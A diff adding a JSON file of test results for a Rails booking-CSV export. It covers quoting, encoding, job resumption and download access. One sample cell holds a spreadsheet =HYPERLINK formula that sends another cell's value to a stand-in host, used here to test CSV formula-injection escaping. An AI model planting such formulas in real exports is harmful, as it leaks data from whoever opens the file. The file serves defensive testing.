@@ -1,0 +1,405 @@
+{
+  "rails": "8.1.2",
+  "sidekiq": "7.3.10",
+  "csv": "3.3.5",
+  "small": {
+    "joined": {
+      "text": "予約番号,イベント名,開催日時,名前,ステータス,備考\n1,夜の天体観測会,2027-08-21 19:00,伊藤,confirmed,\n2,夜の天体観測会,2027-08-21 19:00,星の会, 青木 葵,confirmed,3人で参加します\n3,夜の天体観測会,2027-08-21 19:00,森,confirmed,\"土星の輪\"を見たいです\n4,夜の天体観測会,2027-08-21 19:00,岡田,confirmed,双眼鏡を借りたいです\n車で行きます\n",
+      "read": [
+        {
+          "fields": [
+            "予約番号",
+            "イベント名",
+            "開催日時",
+            "名前",
+            "ステータス",
+            "備考"
+          ]
+        },
+        {
+          "fields": [
+            "1",
+            "夜の天体観測会",
+            "2027-08-21 19:00",
+            "伊藤",
+            "confirmed",
+            null
+          ]
+        },
+        {
+          "fields": [
+            "2",
+            "夜の天体観測会",
+            "2027-08-21 19:00",
+            "星の会",
+            " 青木 葵",
+            "confirmed",
+            "3人で参加します"
+          ]
+        },
+        {
+          "error": "Any value after quoted field isn't allowed in line 1."
+        },
+        {
+          "fields": [
+            "4",
+            "夜の天体観測会",
+            "2027-08-21 19:00",
+            "岡田",
+            "confirmed",
+            "双眼鏡を借りたいです"
+          ]
+        },
+        {
+          "fields": [
+            "車で行きます"
+          ]
+        }
+      ]
+    },
+    "generated": {
+      "text": "予約番号,イベント名,開催日時,名前,ステータス,備考\n1,夜の天体観測会,2027-08-21 19:00,伊藤,confirmed,\n2,夜の天体観測会,2027-08-21 19:00,\"星の会, 青木 葵\",confirmed,3人で参加します\n3,夜の天体観測会,2027-08-21 19:00,森,confirmed,\"\"\"土星の輪\"\"を見たいです\"\n4,夜の天体観測会,2027-08-21 19:00,岡田,confirmed,\"双眼鏡を借りたいです\n車で行きます\"\n",
+      "read": [
+        {
+          "fields": [
+            "予約番号",
+            "イベント名",
+            "開催日時",
+            "名前",
+            "ステータス",
+            "備考"
+          ]
+        },
+        {
+          "fields": [
+            "1",
+            "夜の天体観測会",
+            "2027-08-21 19:00",
+            "伊藤",
+            "confirmed",
+            null
+          ]
+        },
+        {
+          "fields": [
+            "2",
+            "夜の天体観測会",
+            "2027-08-21 19:00",
+            "星の会, 青木 葵",
+            "confirmed",
+            "3人で参加します"
+          ]
+        },
+        {
+          "fields": [
+            "3",
+            "夜の天体観測会",
+            "2027-08-21 19:00",
+            "森",
+            "confirmed",
+            "\"土星の輪\"を見たいです"
+          ]
+        },
+        {
+          "fields": [
+            "4",
+            "夜の天体観測会",
+            "2027-08-21 19:00",
+            "岡田",
+            "confirmed",
+            "双眼鏡を借りたいです\n車で行きます"
+          ]
+        }
+      ]
+    }
+  },
+  "cells": {
+    "plain": [
+      {
+        "text": "1,夜の天体観測会,2027-08-21 19:00,伊藤,confirmed,09012345678\n",
+        "value": "09012345678",
+        "same": true
+      },
+      {
+        "text": "2,夜の天体観測会,2027-08-21 19:00,青木 葵,confirmed,2-3\n",
+        "value": "2-3",
+        "same": true
+      },
+      {
+        "text": "3,夜の天体観測会,2027-08-21 19:00,森,confirmed,+819012345678\n",
+        "value": "+819012345678",
+        "same": true
+      },
+      {
+        "text": "4,夜の天体観測会,2027-08-21 19:00,岡田,confirmed,\"=HYPERLINK(\"\"https://example.test/?n=\"\"&D2,\"\"地図はこちら\"\")\"\n",
+        "value": "=HYPERLINK(\"https://example.test/?n=\"&D2,\"地図はこちら\")",
+        "same": true
+      }
+    ],
+    "safe": [
+      {
+        "text": "\"1\",\"夜の天体観測会\",\"2027-08-21 19:00\",\"伊藤\",\"confirmed\",\"09012345678\"\n",
+        "value": "09012345678",
+        "same": true
+      },
+      {
+        "text": "\"2\",\"夜の天体観測会\",\"2027-08-21 19:00\",\"青木 葵\",\"confirmed\",\"2-3\"\n",
+        "value": "2-3",
+        "same": true
+      },
+      {
+        "text": "\"3\",\"夜の天体観測会\",\"2027-08-21 19:00\",\"森\",\"confirmed\",\"\t+819012345678\"\n",
+        "value": "\t+819012345678",
+        "same": false
+      },
+      {
+        "text": "\"4\",\"夜の天体観測会\",\"2027-08-21 19:00\",\"岡田\",\"confirmed\",\"\t=HYPERLINK(\"\"https://example.test/?n=\"\"&D2,\"\"地図はこちら\"\")\"\n",
+        "value": "\t=HYPERLINK(\"https://example.test/?n=\"&D2,\"地図はこちら\")",
+        "same": false
+      }
+    ]
+  },
+  "bom": "EF BB BF",
+  "cp932": "Encoding::UndefinedConversionError: U+1F52D from UTF-8 to Windows-31J",
+  "broken": {
+    "all": {
+      "status": 500,
+      "exit": 0,
+      "lines": 0
+    },
+    "batches": {
+      "status": 500,
+      "exit": 0,
+      "lines": 0
+    },
+    "stream": {
+      "status": 200,
+      "exit": 0,
+      "lines": 40001
+    }
+  },
+  "job": {
+    "asked": {
+      "state": "requested",
+      "written": 0,
+      "parts": 0,
+      "queued": 1,
+      "read": 0,
+      "mails": 0,
+      "screen": "予約のCSV 作成の順番を待っています。"
+    },
+    "finished": {
+      "state": "finished",
+      "written": 100000,
+      "parts": 0,
+      "queued": 0,
+      "read": 100000,
+      "mails": 1,
+      "screen": "予約のCSV 作成が終わりました（100,000件）。 ダウンロード",
+      "file": {
+        "rows": 100000,
+        "repeated": 0,
+        "missing": 0,
+        "unused": 0
+      }
+    },
+    "again": {
+      "after_finished": 2,
+      "while_requested": 2
+    },
+    "failed": {
+      "state": "failed",
+      "written": 100000,
+      "parts": 0,
+      "queued": 0,
+      "read": 300000,
+      "mails": 0,
+      "screen": "予約のCSV 作成できませんでした。担当者が原因を調べます。"
+    }
+  },
+  "resume": {
+    "scratch_TERM": {
+      "stopped": {
+        "state": "running",
+        "written": 40000,
+        "parts": 0,
+        "queued": 1,
+        "read": 40000,
+        "mails": 0,
+        "screen": "予約のCSV 作成しています（100,000件のうち40,000件）。"
+      },
+      "requeued": 1,
+      "finished": {
+        "state": "finished",
+        "written": 100000,
+        "parts": 0,
+        "queued": 0,
+        "read": 140000,
+        "mails": 1,
+        "screen": "予約のCSV 作成が終わりました（100,000件）。 ダウンロード"
+      },
+      "file": {
+        "rows": 100000,
+        "repeated": 0,
+        "missing": 0,
+        "unused": 0
+      }
+    },
+    "scratch_KILL": {
+      "stopped": {
+        "state": "running",
+        "written": 40000,
+        "parts": 0,
+        "queued": 0,
+        "read": 40000,
+        "mails": 0,
+        "screen": "予約のCSV 作成しています（100,000件のうち40,000件）。"
+      },
+      "requeued": 1,
+      "finished": {
+        "state": "finished",
+        "written": 100000,
+        "parts": 0,
+        "queued": 0,
+        "read": 140000,
+        "mails": 1,
+        "screen": "予約のCSV 作成が終わりました（100,000件）。 ダウンロード"
+      },
+      "file": {
+        "rows": 100000,
+        "repeated": 0,
+        "missing": 0,
+        "unused": 0
+      }
+    },
+    "parts_TERM": {
+      "stopped": {
+        "state": "running",
+        "written": 40000,
+        "parts": 4,
+        "queued": 1,
+        "read": 40000,
+        "mails": 0,
+        "screen": "予約のCSV 作成しています（100,000件のうち40,000件）。"
+      },
+      "requeued": 1,
+      "finished": {
+        "state": "finished",
+        "written": 100000,
+        "parts": 0,
+        "queued": 0,
+        "read": 100000,
+        "mails": 1,
+        "screen": "予約のCSV 作成が終わりました（100,000件）。 ダウンロード"
+      },
+      "file": {
+        "rows": 100000,
+        "repeated": 0,
+        "missing": 0,
+        "unused": 0
+      }
+    },
+    "parts_KILL": {
+      "stopped": {
+        "state": "running",
+        "written": 30000,
+        "parts": 3,
+        "queued": 0,
+        "read": 40000,
+        "mails": 0,
+        "screen": "予約のCSV 作成しています（100,000件のうち30,000件）。"
+      },
+      "requeued": 1,
+      "finished": {
+        "state": "finished",
+        "written": 100000,
+        "parts": 0,
+        "queued": 0,
+        "read": 110000,
+        "mails": 1,
+        "screen": "予約のCSV 作成が終わりました（100,000件）。 ダウンロード"
+      },
+      "file": {
+        "rows": 100000,
+        "repeated": 0,
+        "missing": 0,
+        "unused": 1
+      }
+    }
+  },
+  "duplicated": {
+    "error": "BookingExport::AlreadySaved",
+    "parts": 1,
+    "written": 10000
+  },
+  "access": {
+    "mail": {
+      "host": {
+        "status": 200,
+        "csv": true
+      },
+      "guest": {
+        "status": 200,
+        "csv": true
+      },
+      "nobody": {
+        "status": 200,
+        "csv": true
+      },
+      "left": {
+        "status": 200,
+        "csv": true
+      },
+      "late": {
+        "status": 404,
+        "csv": false
+      },
+      "purged": {
+        "status": 404,
+        "csv": false
+      }
+    },
+    "page": {
+      "host": {
+        "status": 200,
+        "csv": true
+      },
+      "guest": {
+        "status": 404,
+        "csv": false
+      },
+      "nobody": {
+        "status": 401,
+        "csv": false
+      },
+      "left": {
+        "status": 404,
+        "csv": false,
+        "screen": "予約のCSV ダウンロードできません。7日間の保存期間が過ぎたか、担当するイベントが変わっています。"
+      },
+      "late": {
+        "status": 404,
+        "csv": false,
+        "screen": "予約のCSV ダウンロードできません。7日間の保存期間が過ぎたか、担当するイベントが変わっています。"
+      }
+    },
+    "short": {
+      "within": {
+        "status": 200,
+        "csv": true
+      },
+      "after": {
+        "status": 404,
+        "csv": false
+      }
+    },
+    "rewritten": {
+      "status": 404,
+      "csv": false
+    },
+    "signed_id": {
+      "within": true,
+      "after": false
+    }
+  }
+}
